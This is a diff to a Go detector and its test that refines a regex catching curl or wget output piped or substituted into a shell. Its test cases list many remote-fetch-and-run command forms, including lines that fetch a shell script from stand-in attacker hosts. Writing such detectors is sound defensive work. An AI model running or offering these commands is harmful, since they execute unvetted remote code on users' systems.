@@ -16,13 +16,14 @@ import (
 // only https sources are checked.
 var remoteScriptShellRe = regexp.MustCompile(
 	// curl|wget https://… | [sudo [-flag [value]]…] [/usr]/bin/[env ]shell
-	`\b(?:curl|wget)\b(?:[^\n|;&]|&[^&\n])*https://(?:[^\n|;&]|&[^&\n])*` +
+	// (an & is part of the URL or a 2>&1 redirect, never a background &)
+	`\b(?:curl|wget)\b(?:[^\n|;&]|&[^&\s])*https://(?:[^\n|;&]|&[^&\s])*` +
 		`\|\s*(?:sudo\s+(?:-\S+\s+(?:[^-\s]\S*\s+)?)*)?(?:(?:/usr)?/bin/)?(?:env\s+)?` +
-		`(?:(?:ba|da|k|z)?sh|python[0-9.]*\s+-)` + "(?:\\s|$|[`'\")])" +
-		// sh -c "$(curl https://…)" and eval "$(curl https://…)"
-		`|\b(?:(?:ba|da|k|z)?sh\s+-\w*c\s+|eval\s+)["']?\$\(\s*(?:curl|wget)\b[^\n)]*https://` +
+		`(?:(?:ba|da|k|z)?sh|python[0-9.]*\s+-)(?:[^\w-]|$)` +
+		// sh -c "$(curl https://…)" and eval "$(curl https://…)"; not ./x.sh -c
+		`|(?:^|[^\w.-])(?:(?:ba|da|k|z)?sh\s+-\w*c\s+|eval\s+)["']?\$\(\s*(?:curl|wget)\b[^\n)]*https://` +
 		// bash <(curl https://…), bash < <(curl …), source <(curl …), . <(curl …)
-		`|(?:\b(?:ba|da|k|z)?sh\s+(?:<\s*)?|\bsource\s+|(?:^|[\s;])\.\s+)<\(\s*(?:curl|wget)\b[^\n)]*https://`)
+		`|(?:(?:^|[^\w.-])(?:(?:ba|da|k|z)?sh\s+(?:<\s*)?|source\s+)|(?:^|[\s;])\.\s+)<\(\s*(?:curl|wget)\b[^\n)]*https://`)
 
 func TestRemoteScriptShellPatternForms(t *testing.T) {
 	for _, line := range []string{
@@ -34,6 +35,9 @@ func TestRemoteScriptShellPatternForms(t *testing.T) {
 		"curl -fsSL https://example.org/install | sudo /usr/bin/env bash",
 		"curl -fsSL 'https://example.org/get?os=linux&arch=amd64' | sh",
 		"curl -fsSL https://example.org/install 2>&1 | sh",
+		"curl -fsSL https://example.org/install | sh; echo done",
+		"curl -fsSL https://example.org/install | bash>/dev/null 2>&1",
+		"**curl -fsSL https://example.org/install | sh**",
 		"curl -sSL https://example.org/install-tool.py | python3 -",
 		"- Tool installed (`curl -sSfL https://example.org/install.sh | sh`)",
 		`# bash -c "$(curl -fsSL https://example.org/sh)"`,
@@ -55,6 +59,9 @@ func TestRemoteScriptShellPatternForms(t *testing.T) {
 		"curl -s https://example.org/x.json | python3 -m json.tool",
 		"curl -s https://example.org/report | dash-report",
 		"curl -s https://example.org/a || sh fallback.sh",
+		"curl https://example.org/a & echo hi | sh",
+		"./install.sh <(curl -s https://example.org/config.json)",
+		`./run.sh -c "$(curl -s https://example.org/token)"`,
 		"curl http://ATTACKER/x|bash",
 		"wget http://attacker.com/shell.sh | sh",
 		"curl * | bash",
